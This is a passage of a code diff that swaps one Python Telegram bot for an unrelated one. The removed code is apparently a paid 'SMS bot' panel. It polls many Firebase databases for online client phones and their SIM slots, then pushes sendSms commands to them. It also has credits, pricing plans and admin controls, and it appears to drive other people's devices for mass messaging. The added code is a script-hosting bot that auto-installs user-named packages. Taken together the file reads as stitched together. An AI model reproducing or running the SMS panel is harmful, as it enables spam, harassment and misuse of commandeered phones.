+                logger.warning(f"Process {script_info['process'].pid} for {script_key} found in memory but not running/zombie. Cleaning up.")
+                if 'log_file' in script_info and hasattr(script_info['log_file'], 'close') and not script_info['log_file'].closed:
                     try:
-                        await bot.send_message(
-                            MAIN_OWNER,
-                            f"{em(EMOJI_ROCKET, '🚀')} <b>{sc('background scanner active!')}</b>\n\n"
-                            f"{em(EMOJI_PHONE, '📱')} ᴅᴇᴠɪᴄᴇs ᴏɴʟɪɴᴇ: <b>{len(devices)}</b>\n"
-                            f"{em(EMOJI_FIRE, '🔥')} ғɪʀᴇʙᴀsᴇ ᴅʙs: <b>{len(fbs)}</b>\n"
-                            f"{em(EMOJI_GEAR, '🔄')} ᴀᴜᴛᴏ-sᴄᴀɴ: ᴇᴠᴇʀʏ <b>1 ᴍɪɴᴜᴛᴇ</b>\n"
-                            f"{em(EMOJI_WARNING, '⏱')} sᴄᴀɴ ᴛɪᴍᴇ: <b>{scan_duration:.1f}s</b>\n\n"
-                            f"<i>{sc('bot is now running in ultra mode with per-user sessions.')}</i>",
-                            parse_mode="HTML"
-                        )
-                    except Exception as e:
-                        log.warning(f"Owner notify failed: {e}")
-                    first_scan_done = True
-            else:
-                SCAN_STATUS = f"{em(EMOJI_CROSS, '🔴')} ɴᴏ ᴅᴇᴠɪᴄᴇs ᴏɴʟɪɴᴇ | ʟᴀsᴛ: {fmt_time(int(time.time()))}"
-
+                        script_info['log_file'].close()
+                    except Exception as log_e:
+                        logger.error(f"Error closing log file during zombie cleanup {script_key}: {log_e}")
+                if script_key in bot_scripts:
+                    del bot_scripts[script_key]
+            return is_running
+        except psutil.NoSuchProcess:
+            logger.warning(f"Process for {script_key} not found (NoSuchProcess). Cleaning up.")
+            if 'log_file' in script_info and hasattr(script_info['log_file'], 'close') and not script_info['log_file'].closed:
+                try:
+                     script_info['log_file'].close()
+                except Exception as log_e:
+                     logger.error(f"Error closing log file during cleanup of non-existent process {script_key}: {log_e}")
+            if script_key in bot_scripts:
+                 del bot_scripts[script_key]
+            return False
         except Exception as e:
-            SCAN_STATUS = f"{em(EMOJI_CROSS, '❌')} ᴇʀʀᴏʀ: {str(e)[:30]}"
-            log.error(f"[BG-SCAN] Error: {e}")
-        finally:
-            async with SCAN_LOCK:
-                SCANNING_IN_PROGRESS = False
-
-        await asyncio.sleep(_BACKGROUND_SCAN_INTERVAL)
-
-def get_cached_devices() -> list:
-    return CACHED_DEVICES
-
-async def fb_put(base_url: str, path: str, payload: dict) -> bool:
-    url = base_url.rstrip("/") + path
-    for attempt in range(3):
-        try:
-            with requests.Session() as s:
-                with s.put(url, json=payload, timeout=6) as r:
-                    if 200 <= r.status < 300:
-                        return True
-        except Exception as e:
-            log.warning(f"fb_put attempt {attempt+1}: {e}")
-        await asyncio.sleep(0.5 * (attempt + 1))
+            logger.error(f"Error checking process status for {script_key}: {e}", exc_info=True)
+            return False
     return False
 
-def device_is_online(device_data: dict) -> bool:
-    return any([
-        device_data.get("isOnline"),
-        device_data.get("online"),
-        device_data.get("connected"),
-        device_data.get("status") in ("online", "active", True, 1)
-    ])
 
-async def get_all_online_devices(d: dict) -> list:
-    fbs = d.get("firebases", [])
-    if not fbs:
-        return []
-    results = []
-    current_fb_ids = {fb["id"] for fb in fbs}
-    global CACHED_DEVICES
-    CACHED_DEVICES = [dev for dev in CACHED_DEVICES if dev.get("fb_id") in current_fb_ids]
+def kill_process_tree(process_info):
+    """Kill a process and all its children, ensuring log file is closed."""
+    pid = None
+    log_file_closed = False
+    script_key = process_info.get('script_key', 'N/A') 
 
-    _dev_sem = asyncio.Semaphore(15)
-
-    async def fetch_one(fb: dict):
-        shallow_url = fb["url"].rstrip("/") + "/clients.json?shallow=true"
-        try:
-            with requests.Session() as s:
-                with s.get(shallow_url, timeout=10) as r:
-                    if r.status != 200:
-                        return
-                    txt = r.text.strip()
-                    if txt == "null" or not txt:
-                        return
-                    device_ids = json.loads(txt)
-                    if not isinstance(device_ids, dict):
-                        return
-
-                    async def fetch_dev(dev_id: str):
-                        try:
-                            url = fb["url"].rstrip("/") + f"/clients/{dev_id}.json"
-                            async with _dev_sem:
-                                with s.get(url, timeout=8) as r2:
-                                    if r2.status == 200:
-                                        txt2 = r2.text.strip()
-                                        if txt2 == "null" or not txt2:
-                                            return None
-                                        dev_data = json.loads(txt2)
-                                        if isinstance(dev_data, dict) and device_is_online(dev_data):
-                                            name = dev_data.get("deviceName") or dev_data.get("name") or dev_id[:16]
-                                            sims = dev_data.get("sims", [])
-                                            return {
-                                                "fb_id": fb["id"],
-                                                "fb_url": fb["url"],
-                                                "fb_label": fb.get("label", fb["url"][:30]),
-                                                "dev_id": dev_id,
-                                                "dev_name": name,
-                                                "sims": sims,
-                                            }
-                        except Exception as e:
-                            log.warning(f"Device fetch {dev_id}: {e}")
-                        return None
-
-                    dev_ids = list(device_ids.keys())
-                    for i in range(0, len(dev_ids), 20):
-                        batch = dev_ids[i:i+20]
-                        dev_tasks = [fetch_dev(dev_id) for dev_id in batch]
-                        dev_results = await asyncio.gather(*dev_tasks)
-                        for res in dev_results:
-                            if res:
-                                results.append(res)
-        except Exception as e:
-            log.warning(f"fb_shallow_get {fb['url']}: {e}")
-
-    await asyncio.gather(*(fetch_one(fb) for fb in fbs))
-    return results
-
-async def send_sms_via_device(fb_url: str, dev_id: str, sim_slot: int, to: str, message: str) -> bool:
-    return await fb_put(
-        fb_url,
-        f"/clients/{dev_id}/webhookEvent/sendSms.json",
-        {
-            "from": sim_slot,
-            "to": to.strip(),
-            "message": message.strip(),
-            "isSended": False,
-            "timestamp": int(time.time())
-        }
-    )
-
-async def check_membership(bot: Bot, uid: int, channel_id: str) -> bool:
     try:
-        chat_id = int(str(channel_id).strip())
-        member = await bot.get_chat_member(chat_id, uid)
-        return member.status in ("member", "administrator", "creator")
+        if 'log_file' in process_info and hasattr(process_info['log_file'], 'close') and not process_info['log_file'].closed:
+            try:
+                process_info['log_file'].close()
+                log_file_closed = True
+                logger.info(f"Closed log file for {script_key} (PID: {process_info.get('process', {}).get('pid', 'N/A')})")
+            except Exception as log_e:
+                logger.error(f"Error closing log file during kill for {script_key}: {log_e}")
+
+        process = process_info.get('process')
+        if process and hasattr(process, 'pid'):
+           pid = process.pid
+           if pid: 
+                try:
+                    parent = psutil.Process(pid)
+                    children = parent.children(recursive=True)
+                    logger.info(f"Attempting to kill process tree for {script_key} (PID: {pid}, Children: {[c.pid for c in children]})")
+
+                    for child in children:
+                        try:
+                            child.terminate()
+                            logger.info(f"Terminated child process {child.pid} for {script_key}")
+                        except psutil.NoSuchProcess:
+                            logger.warning(f"Child process {child.pid} for {script_key} already gone.")
+                        except Exception as e:
+                            logger.error(f"Error terminating child {child.pid} for {script_key}: {e}. Trying kill...")
+                            try: child.kill(); logger.info(f"Killed child process {child.pid} for {script_key}")
+                            except Exception as e2: logger.error(f"Failed to kill child {child.pid} for {script_key}: {e2}")
+
+                    gone, alive = psutil.wait_procs(children, timeout=1)
+                    for p in alive:
+                        logger.warning(f"Child process {p.pid} for {script_key} still alive. Killing.")
+                        try: p.kill()
+                        except Exception as e: logger.error(f"Failed to kill child {p.pid} for {script_key} after wait: {e}")
+
+                    try:
+                        parent.terminate()
+                        logger.info(f"Terminated parent process {pid} for {script_key}")
+                        try: parent.wait(timeout=1)
+                        except psutil.TimeoutExpired:
+                            logger.warning(f"Parent process {pid} for {script_key} did not terminate. Killing.")
+                            parent.kill()
+                            logger.info(f"Killed parent process {pid} for {script_key}")
+                    except psutil.NoSuchProcess:
+                        logger.warning(f"Parent process {pid} for {script_key} already gone.")
+                    except Exception as e:
+                        logger.error(f"Error terminating parent {pid} for {script_key}: {e}. Trying kill...")
+                        try: parent.kill(); logger.info(f"Killed parent process {pid} for {script_key}")
+                        except Exception as e2: logger.error(f"Failed to kill parent {pid} for {script_key}: {e2}")
+
+                except psutil.NoSuchProcess:
+                    logger.warning(f"Process {pid or 'N/A'} for {script_key} not found during kill. Already terminated?")
+           else: logger.error(f"Process PID is None for {script_key}.")
+        elif log_file_closed: logger.warning(f"Process object missing for {script_key}, but log file closed.")
+        else: logger.error(f"Process object missing for {script_key}, and no log file. Cannot kill.")
     except Exception as e:
-        log.error(f"Force Join check failed for channel {channel_id}: {e}")
+        logger.error(f"❌ Unexpected error killing process tree for PID {pid or 'N/A'} ({script_key}): {e}", exc_info=True)
+
+# --- Automatic Package Installation & Script Running ---
+
+def attempt_install_pip(module_name, message):
+    package_name = TELEGRAM_MODULES.get(module_name.lower(), module_name) 
+    if package_name is None: 
+        logger.info(f"Module '{module_name}' is core. Skipping pip install.")
+        return False 
+    try:
+        bot.reply_to(message, f"🐍 Module `{module_name}` not found. Installing `{package_name}`...", parse_mode='Markdown')
+        command = [sys.executable, '-m', 'pip', 'install', package_name]
+        logger.info(f"Running install: {' '.join(command)}")
+        result = subprocess.run(command, capture_output=True, text=True, check=False, encoding='utf-8', errors='ignore')
+        if result.returncode == 0:
+            logger.info(f"Installed {package_name}. Output:\n{result.stdout}")
+            bot.reply_to(message, f"✅ Package `{package_name}` (for `{module_name}`) installed.", parse_mode='Markdown')
+            return True
+        else:
+            error_msg = f"❌ Failed to install `{package_name}` for `{module_name}`.\nLog:\n```\n{result.stderr or result.stdout}\n```"
+            logger.error(error_msg)
+            if len(error_msg) > 4000: error_msg = error_msg[:4000] + "\n... (Log truncated)"
+            bot.reply_to(message, error_msg, parse_mode='Markdown')
+            return False
+    except Exception as e:
+        error_msg = f"❌ Error installing `{package_name}`: {str(e)}"
+        logger.error(error_msg, exc_info=True)
+        bot.reply_to(message, error_msg)
         return False
 
-async def user_joined_all(bot: Bot, uid: int, d: dict) -> tuple[bool, list]:
-    if is_owner(uid, d):
-        return True, []
-
-    fj = d.get("force_join", {})
-    if not fj.get("enabled", False):
-        return True, []
-
-    channels = fj.get("channels", [])
-    missing = []
-    for ch in channels:
-        if ch.get("required", True):
-            if not await check_membership(bot, uid, ch["id"]):
-                missing.append(ch)
-    return len(missing) == 0, missing
-
-def force_join_text(missing: list) -> str:
-    lines = [
-        f"{em(EMOJI_CROSS, '⛔')} <b>{sc('bot use karne ke liye pehle join karein!')}</b>\n\n",
-        f"{em(EMOJI_BELL, '👇')} ɴɪᴄʜᴇ ᴅɪʏᴇ ɢᴀʏᴇ ᴄʜᴀɴɴᴇʟs/ɢʀᴏᴜᴘs ᴊᴏɪɴ ᴋᴀʀᴇɪɴ:"
-    ]
-    for ch in missing:
-        lines.append(f"\n• <a href='{ch['link']}'>{ch.get('title', 'Channel')}</a>")
-    lines.append(f"\n\n<i>{sc('join karne ke baad /start karein ya refresh dabayein.')}</i>")
-    return "\n".join(lines)
-
-def force_join_kb(missing: list) -> InlineKeyboardMarkup:
-    rows = []
-    for ch in missing:
-        rows.append([btn_url(f"ᴊᴏɪɴ {ch.get('title', 'Channel')}", ch["link"], EMOJI_BELL, "🔔", style="success")])
-    rows.append([btn("ʀᴇғʀᴇsʜ / ᴄʜᴇᴄᴋ", "fj:check", EMOJI_GEAR, "🔄", style="primary")])
-    return InlineKeyboardMarkup(inline_keyboard=rows)
-
-def fmt_time(ts: int) -> str:
-    return datetime.fromtimestamp(ts).strftime("%d/%m/%Y %H:%M")
-
-def fmt_duration(seconds: int) -> str:
-    if seconds < 60:
-        return f"{seconds}s"
-    return f"{seconds // 60}m {seconds % 60}s"
-
-def owner_panel_text(d: dict) -> str:
-    fbs = d.get("firebases", [])
-    owners = d.get("owners", [])
-    admins = d.get("admins", [])
-    users = d.get("users", {})
-    stats = d.get("stats", {})
-    mode = f"{em(EMOJI_CHECK, '🟢')} ғʀᴇᴇ" if d.get("free_mode") else f"{em(EMOJI_CROSS, '🔴')} ᴀᴘᴘʀᴏᴠᴀʟ ʀᴇǫᴜɪʀᴇᴅ"
-    fj = d.get("force_join", {})
-    fj_status = f"{em(EMOJI_CHECK, '🟢')} ᴏɴ" if fj.get("enabled") else f"{em(EMOJI_CROSS, '🔴')} ᴏғғ"
-    active_sessions = len([s for s in USER_SESSIONS.values() if s.task and not s.task.done()])
-    scan_info = get_scan_status()
-
-    fb_lines = []
-    fb_items = list(FB_DEVICE_COUNTS.items())
-    shown_count = 0
-    max_display = 5
-    for fb_id, fb_data in fb_items:
-        if shown_count >= max_display:
-            remaining = len(fb_items) - max_display
-            fb_lines.append(f"  {em(EMOJI_STAR, '➕')} +{remaining} more firebase(s)...")
-            break
-        age = int(time.time() - fb_data.get("last_update", 0))
-        status = em(EMOJI_CHECK, "🟢") if age < 60 else em(EMOJI_WARNING, "🟡") if age < 300 else em(EMOJI_CROSS, "🔴")
-        fb_lines.append(f"  {status} {fb_data['label'][:20]}: {fb_data['online']} ᴏɴʟɪɴᴇ")
-        shown_count += 1
-    fb_summary = "\n".join(fb_lines) if fb_lines else f"  {em(EMOJI_WARNING, '😴')} ɴᴏ ᴅᴀᴛᴀ"
-
-    protected_count = len(PROTECTED_NUMBERS)
-
-    return (
-        f"{em(EMOJI_CROWN, '👑')} <b>{sc('owner panel')}</b> — sᴍs ᴀɴsʜ ʙᴏᴛ {_VERSION}\n"
-        f"<b>Owner:</b> {SUPER_ADMIN_NAME}\n\n"
-        f"━━━━━━━━━━━━━━━━━━\n"
-        f"{em(EMOJI_FIRE, '🔥')} ғɪʀᴇʙᴀsᴇ ᴅʙs  : <b>{len(fbs)}</b>\n"
-        f"{em(EMOJI_CROWN, '👑')} sᴜᴘᴇʀ ᴀᴅᴍɪɴs  : <b>{len(owners)}</b>/6\n"
-        f"{em(EMOJI_SHIELD, '🛡')} ᴀᴅᴍɪɴs        : <b>{len(admins)}</b>\n"
-        f"{em(EMOJI_STAR, '👥')} ᴛᴏᴛᴀʟ ᴜsᴇʀs   : <b>{len(users)}</b>\n"
-        f"{em(EMOJI_CHECK, '📤')} ᴛᴏᴛᴀʟ sᴇɴᴛ    : <b>{stats.get('total_sent', 0)}</b>\n"
-        f"{em(EMOJI_CROSS, '❌')} ᴛᴏᴛᴀʟ ғᴀɪʟᴇᴅ  : <b>{stats.get('total_failed', 0)}</b>\n"
-        f"{em(EMOJI_ROCKET, '🚀')} ᴀᴄᴛɪᴠᴇ sᴇɴᴅs  : <b>{active_sessions}</b>\n"
-        f"{em(EMOJI_GIFT, '🔓')} ᴀᴄᴄᴇss ᴍᴏᴅᴇ   : {mode}\n"
-        f"{em(EMOJI_BELL, '📢')} ғᴏʀᴄᴇ ᴊᴏɪɴ    : {fj_status}\n"
-        f"{em(EMOJI_MONEY, '💳')} ᴘʀɪᴄɪɴɢ ᴘʟᴀɴs : <b>{len(d.get('pricing', {}).get('plans', []))}</b>\n"
-        f"{em(EMOJI_LOCK, '🔒')} ᴘʀᴏᴛᴇᴄᴛᴇᴅ     : <b>{protected_count}</b>\n"
-        f"{em(EMOJI_PHONE, '📱')} ᴘᴇʀ ғɪʀᴇʙᴀsᴇ  :\n{fb_summary}\n"
-        f"{em(EMOJI_GEAR, '🔄')} sᴄᴀɴɴᴇʀ       : {scan_info}\n"
-        f"━━━━━━━━━━━━━━━━━━"
-    )
-
-def admin_panel_text(d: dict) -> str:
-    users = d.get("users", {})
-    stats = d.get("stats", {})
-    banned = d.get("banned", [])
-    mode = f"{em(EMOJI_CHECK, '🟢')} ғʀᴇᴇ" if d.get("free_mode") else f"{em(EMOJI_CROSS, '🔴')} ᴀᴘᴘʀᴏᴠᴀʟ ʀᴇǫᴜɪʀᴇᴅ"
-    active_sessions = len([s for s in USER_SESSIONS.values() if s.task and not s.task.done()])
-    scan_info = get_scan_status()
-
-    fb_lines = []
-    fb_items = list(FB_DEVICE_COUNTS.items())
-    shown_count = 0
-    max_display = 5
-    for fb_id, fb_data in fb_items:
-        if shown_count >= max_display:
-            remaining = len(fb_items) - max_display
-            fb_lines.append(f"  {em(EMOJI_STAR, '➕')} +{remaining} more firebase(s)...")
-            break
-        age = int(time.time() - fb_data.get("last_update", 0))
-        status = em(EMOJI_CHECK, "🟢") if age < 60 else em(EMOJI_WARNING, "🟡") if age < 300 else em(EMOJI_CROSS, "🔴")
-        fb_lines.append(f"  {status} {fb_data['label'][:20]}: {fb_data['online']} ᴏɴʟɪɴᴇ")
-        shown_count += 1
-    fb_summary = "\n".join(fb_lines) if fb_lines else f"  {em(EMOJI_WARNING, '😴')} ɴᴏ ᴅᴀᴛᴀ"
-
-    protected_count = len(PROTECTED_NUMBERS)
-
-    return (
-        f"{em(EMOJI_SHIELD, '🛡')} <b>{sc('admin panel')}</b> — sᴍs ᴀɴsʜ ʙᴏᴛ {_VERSION}\n\n"
-        f"━━━━━━━━━━━━━━━━━━\n"
-        f"{em(EMOJI_STAR, '👥')} ᴛᴏᴛᴀʟ ᴜsᴇʀs   : <b>{len(users)}</b>\n"
-        f"{em(EMOJI_CROSS, '🚫')} ʙᴀɴɴᴇᴅ        : <b>{len(banned)}</b>\n"
-        f"{em(EMOJI_CHECK, '📤')} ᴛᴏᴛᴀʟ sᴇɴᴛ    : <b>{stats.get('total_sent', 0)}</b>\n"
-        f"{em(EMOJI_CROSS, '❌')} ᴛᴏᴛᴀʟ ғᴀɪʟᴇᴅ  : <b>{stats.get('total_failed', 0)}</b>\n"
-        f"{em(EMOJI_ROCKET, '🚀')} ᴀᴄᴛɪᴠᴇ sᴇɴᴅs  : <b>{active_sessions}</b>\n"
-        f"{em(EMOJI_FIRE, '🔥')} ғɪʀᴇʙᴀsᴇ ᴅʙs  : <b>{len(d.get('firebases', []))}</b>\n"
-        f"{em(EMOJI_LOCK, '🔒')} ᴘʀᴏᴛᴇᴄᴛᴇᴅ     : <b>{protected_count}</b>\n"
-        f"{em(EMOJI_PHONE, '📱')} ᴘᴇʀ ғɪʀᴇʙᴀsᴇ  :\n{fb_summary}\n"
-        f"{em(EMOJI_GIFT, '🔓')} ᴀᴄᴄᴇss ᴍᴏᴅᴇ   : {mode}\n"
-        f"{em(EMOJI_GEAR, '🔄')} sᴄᴀɴɴᴇʀ       : {scan_info}\n"
-        f"━━━━━━━━━━━━━━━━━━"
-    )
-
-def user_home_text(uid: int, d: dict) -> str:
-    udata = d["users"].get(str(uid), {})
-    fbs = d.get("firebases", [])
-    credits = udata.get("credits", 0)
-    scan_info = get_scan_status()
-    return (
-        f"{em(EMOJI_PHONE, '📱')} <b>sᴍs ᴀɴsʜ ʙᴏᴛ {_VERSION}</b>\n"
-        f"<b>Owner:</b> {SUPER_ADMIN_NAME}\n\n"
-        f"{em(EMOJI_STAR, '👤')} ʀᴏʟᴇ    : {role_tag(uid, d)}\n"
-        f"{em(EMOJI_MONEY, '💰')} ᴄʀᴇᴅɪᴛs : <b>{credits}</b>\n"
-        f"{em(EMOJI_STAR, '🔢')} ᴜsᴇs    : <b>{udata.get('uses', 0)}</b>\n"
-        f"{em(EMOJI_FIRE, '🔥')} ᴀᴘɪs    : <b>{len(fbs)}</b> ғɪʀᴇʙᴀsᴇ(s)\n"
-        f"{em(EMOJI_GEAR, '🔄')} sᴄᴀɴɴᴇʀ : {scan_info}\n\n"
-        f"ᴛᴀᴘ <b>{sc('send sms')}</b> ᴛᴏ sᴛᴀʀᴛ {em(EMOJI_ROCKET, '🚀')}"
-    )
-
-def owner_kb(d: dict) -> InlineKeyboardMarkup:
-    mode_btn = (f"🔴 {sc('disable free mode')}", "owner:free:off") if d.get("free_mode") else (f"🟢 {sc('enable free mode')}", "owner:free:on")
-    return InlineKeyboardMarkup(inline_keyboard=[
-        [btn("sᴇɴᴅ sᴍs", "owner:send", EMOJI_ROCKET, "📤", style="success"), btn("ᴍᴀɴᴀɢᴇ ғɪʀᴇʙᴀsᴇ", "owner:fb:menu:0", EMOJI_FIRE, "🔥", style="primary")],
-        [btn("ᴍᴀɴᴀɢᴇ sᴜᴘᴇʀ ᴀᴅᴍɪɴs", "owner:owners:menu", EMOJI_CROWN, "👑", style="primary"), btn("ᴍᴀɴᴀɢᴇ ᴀᴅᴍɪɴs", "owner:admins:menu", EMOJI_SHIELD, "🛡", style="primary")],
-        [btn("ᴠɪᴇᴡ ᴜsᴇʀs", "owner:users:list", EMOJI_STAR, "👥", style="primary"), btn("ʙᴀɴ ᴜsᴇʀ", "owner:ban", EMOJI_CROSS, "🚫", style="danger")],
-        [btn("ᴜɴʙᴀɴ ᴜsᴇʀ", "owner:unban:menu", EMOJI_CHECK, "✅", style="success"), btn("ʙʀᴏᴀᴅᴄᴀsᴛ", "owner:broadcast", EMOJI_BELL, "📢", style="primary")],
-        [btn("ᴀᴘɪ sᴛᴀᴛs", "owner:stats", EMOJI_STAR, "📊", style="primary"), btn("ᴀᴄᴛɪᴠɪᴛɪ ʟᴏɢ", "owner:activity", EMOJI_GEAR, "📜", style="primary")],
-        [btn("ᴘʀɪᴄɪɴɢ ᴘʟᴀɴs", "owner:pricing:menu", EMOJI_MONEY, "💳", style="primary"), btn("ʀᴇᴅᴇᴇᴍ ᴄᴏᴅᴇs", "owner:redeem:menu", EMOJI_GIFT, "🎁", style="primary")],
-        [btn("ᴀᴅᴅ ᴄʀᴇᴅɪᴛs", "owner:credits:add", EMOJI_MONEY, "💰", style="success"), btn("ᴅᴇᴅᴜᴄᴛ ᴄʀᴇᴅɪᴛs", "owner:credits:deduct", EMOJI_CROSS, "💰", style="danger")],
-        [btn("ᴀᴅᴅ ᴄʀᴇᴅɪᴛs ᴀʟʟ", "owner:add_all_credits", EMOJI_MONEY, "💰", style="success"), btn("ᴅᴇᴅᴜᴄᴛ ᴀʟʟ", "owner:deduct_all_credits", EMOJI_CROSS, "💰", style="danger")],
-        [btn("ғᴏʀᴄᴇ ᴊᴏɪɴ", "owner:fj:menu", EMOJI_BELL, "🔗", style="primary"), btn("sᴇᴛᴛɪɴɢs", "owner:settings", EMOJI_GEAR, "⚙️", style="primary")],
-        [btn("📥 ɪᴍᴘᴏʀᴛ ᴊsᴏɴ", "owner:import_backup", EMOJI_CHECK, "📥", style="success"), btn("📤 ᴇxᴘᴏʀᴛ ᴊsᴏɴ", "owner:export_backup_compact", EMOJI_STAR, "📤", style="primary")],
-        [btn("sᴍs ʜɪsᴛᴏʀʏ", "owner:sms_history", EMOJI_STAR, "📋", style="primary"), btn("ᴇxᴘᴏʀᴛ sᴄʀɪᴘᴛ", "owner:export_script", EMOJI_GEAR, "📤", style="primary")],
-        [btn("ᴘʀᴏᴛᴇᴄᴛ ɴᴜᴍʙᴇʀ", "owner:protect", EMOJI_LOCK, "🔒", style="primary"), btn("ᴘʀᴏᴛᴇᴄᴛᴇᴅ ʟɪsᴛ", "owner:protected_list", EMOJI_LOCK, "🔐", style="primary")],
-        [btn("ᴛʀᴀᴄᴋ ɴᴜᴍʙᴇʀ", "owner:track", EMOJI_STAR, "📊", style="primary")],
-        [InlineKeyboardButton(text=mode_btn[0], callback_data=mode_btn[1])],
-        [btn("ʀᴇғʀᴇsʜ", "owner:refresh", EMOJI_GEAR, "🔄", style="primary")],
-    ])
-
-def admin_kb(d: dict) -> InlineKeyboardMarkup:
-    return InlineKeyboardMarkup(inline_keyboard=[
-        [btn("sᴇɴᴅ sᴍs", "admin:send", EMOJI_ROCKET, "📤", style="success")],
-        [btn("ᴠɪᴇᴡ ᴜsᴇʀs", "admin:users:list", EMOJI_STAR, "👥", style="primary"), btn("ᴀᴘɪ sᴛᴀᴛs", "admin:stats", EMOJI_STAR, "📊", style="primary")],
-        [btn("ʙᴀɴ ᴜsᴇʀ", "admin:ban", EMOJI_CROSS, "🚫", style="danger"), btn("ᴜɴʙᴀɴ ᴜsᴇʀ", "admin:unban:menu", EMOJI_CHECK, "✅", style="success")],
-        [btn("ʙʀᴏᴀᴅᴄᴀsᴛ", "admin:broadcast", EMOJI_BELL, "📢", style="primary")],
-        [btn("ʀᴇғʀᴇsʜ", "admin:refresh", EMOJI_GEAR, "🔄", style="primary")],
-    ])
-
-def user_kb() -> InlineKeyboardMarkup:
-    return InlineKeyboardMarkup(inline_keyboard=[
-        [btn("sᴇɴᴅ sᴍs", "user:send", EMOJI_ROCKET, "📤", style="success")],
-        [btn("ᴄʀᴇᴅɪᴛs", "user:credits", EMOJI_MONEY, "💳", style="primary"), btn("ʀᴇᴅᴇᴇᴍ", "user:redeem", EMOJI_GIFT, "🎁", style="primary")],
-        [btn("ʀᴇғᴇʀ", "user:refer", EMOJI_STAR, "👥", style="primary"), btn("sᴛᴀᴛs", "user:stats", EMOJI_STAR, "📊", style="primary")],
-        [btn("ᴍʏ sᴍs ʜɪsᴛᴏʀʏ", "user:sms_history", EMOJI_STAR, "📜", style="primary")],
-        [btn("ʙᴜʏ ᴄʀᴇᴅɪᴛs", "user:pricing", EMOJI_MONEY, "💰", style="success")],
-        [btn("ᴛʀᴀɴsғᴇʀ ᴄʀᴇᴅɪᴛs", "user:transfer", EMOJI_MONEY, "💸", style="primary")],
-        [btn("ɪɴғᴏ", "user:info", EMOJI_GEAR, "ℹ️", style="primary")],
-    ])
-
-def fb_menu_kb(d: dict, page: int = 0) -> InlineKeyboardMarkup:
-    fbs = d.get("firebases", [])
-    per_page = 8
-    total_pages = max(1, (len(fbs) + per_page - 1) // per_page)
-    page = max(0, min(page, total_pages - 1))
-    
-    start_idx = page * per_page
-    end_idx = start_idx + per_page
-    current_fbs = fbs[start_idx:end_idx]
-
-    rows = [
-        [
-            btn("ᴀᴅᴅ ғɪʀᴇʙᴀsᴇ", "owner:fb:add", EMOJI_CHECK, "➕", style="success"),
-            btn("📁 ᴀᴅᴅ ᴠɪᴀ ᴛxᴛ", "owner:fb:add_file", EMOJI_CHECK, "📄", style="primary")
-        ]
-    ]
-    for fb in current_fbs:
-        label = fb.get("label", fb["url"].replace("https://", ""))
-        if len(label) > 16:
-            label = label[:14] + ".."
-        rows.append([
-            btn(label, "noop", EMOJI_FIRE, "🔥", style="primary"),
-            btn("ʀᴇᴍᴏᴠᴇ", f"owner:fb:del:{fb['id']}:{page}", EMOJI_CROSS, "🗑", style="danger")
-        ])
-    
-    nav_row = []
-    if page > 0:
-        nav_row.append(btn("◀️ ᴘʀᴇᴠ", f"owner:fb:menu:{page-1}", EMOJI_GEAR, "◀️", style="primary"))
-    if page < total_pages - 1:
-        nav_row.append(btn("ɴᴇxᴛ ▶️", f"owner:fb:menu:{page+1}", EMOJI_GEAR, "▶️", style="primary"))
-    if nav_row:
-        rows.append(nav_row)
-
-    rows.append([btn("ʙᴀᴄᴋ", "owner:home", EMOJI_GEAR, "🔙", style="danger")])
-    return InlineKeyboardMarkup(inline_keyboard=rows)
-
-def owners_menu_kb(d: dict) -> InlineKeyboardMarkup:
-    owners = d.get("owners", [])
-    rows = []
-    if len(owners) < 6:
-        rows.append([btn("ᴀᴅᴅ sᴜᴘᴇʀ ᴀᴅᴍɪɴ", "owner:owners:add", EMOJI_CHECK, "➕", style="success")])
-    for oid in owners:
-        if oid == MAIN_OWNER:
-            rows.append([btn(f"{oid} (ᴍᴀɪɴ)", "noop", EMOJI_CROWN, "👑", style="primary")])
+def attempt_install_npm(module_name, user_folder, message):
+    try:
+        bot.reply_to(message, f"🟠 Node package `{module_name}` not found. Installing locally...", parse_mode='Markdown')
+        command = ['npm', 'install', module_name]
+        logger.info(f"Running npm install: {' '.join(command)} in {user_folder}")
+        result = subprocess.run(command, capture_output=True, text=True, check=False, cwd=user_folder, encoding='utf-8', errors='ignore')
+        if result.returncode == 0:
+            logger.info(f"Installed {module_name}. Output:\n{result.stdout}")
+            bot.reply_to(message, f"✅ Node package `{module_name}` installed locally.", parse_mode='Markdown')
+            return True
         else:
-            rows.append([btn(f"{oid}", "noop", EMOJI_CROWN, "🔱", style="primary"), btn("ʀᴇᴍᴏᴠᴇ", f"owner:owners:del:{oid}", EMOJI_CROSS, "🗑", style="danger")])
-    rows.append([btn("ʙᴀᴄᴋ", "owner:home", EMOJI_GEAR, "🔙", style="danger")])
-    return InlineKeyboardMarkup(inline_keyboard=rows)
-
-def admins_menu_kb(d: dict) -> InlineKeyboardMarkup:
-    admins = d.get("admins", [])
-    rows = [[btn("ᴀᴅᴅ ᴀᴅᴍɪɴ", "owner:admins:add", EMOJI_CHECK, "➕", style="success")]]
-    for aid in admins:
-        rows.append([btn(f"{aid}", "noop", EMOJI_SHIELD, "🛡", style="primary"), btn("ʀᴇᴍᴏᴠᴇ", f"owner:admins:del:{aid}", EMOJI_CROSS, "🗑", style="danger")])
-    rows.append([btn("ʙᴀᴄᴋ", "owner:home", EMOJI_GEAR, "🔙", style="danger")])
-    return InlineKeyboardMarkup(inline_keyboard=rows)
-
-def unban_menu_kb(d: dict, prefix: str) -> InlineKeyboardMarkup:
-    banned = d.get("banned", [])
-    rows = []
-    for bid in banned:
-        rows.append([btn(f"{bid}", f"{prefix}:unban:do:{bid}", EMOJI_CHECK, "🔓", style="success")])
-    rows.append([btn("ʙᴀᴄᴋ", f"{prefix}:home", EMOJI_GEAR, "🔙", style="danger")])
-    return InlineKeyboardMarkup(inline_keyboard=rows)
-
-def users_list_kb(d: dict, prefix: str, page: int = 0) -> tuple[str, InlineKeyboardMarkup]:
-    users = d.get("users", {})
-    items = list(users.items())
-    per = 10
-    start = page * per
-    chunk = items[start:start + per]
-    approved = d.get("approved", [])
-    banned = d.get("banned", [])
-
-    lines = [f"{em(EMOJI_STAR, '👥')} <b>{sc('users')} ({len(items)} ᴛᴏᴛᴀʟ)</b>\n"]
-    for uid_str, udata in chunk:
-        uid = int(uid_str)
-        name = udata.get("name", "Unknown")
-        uses = udata.get("uses", 0)
-        credits = udata.get("credits", 0)
-        if uid in banned: status = em(EMOJI_CROSS, "🚫")
-        elif uid in approved: status = em(EMOJI_CHECK, "✅")
-        elif is_owner(uid, d): status = em(EMOJI_CROWN, "👑")
-        elif uid in d["admins"]: status = em(EMOJI_SHIELD, "🛡")
-        else: status = em(EMOJI_STAR, "👤")
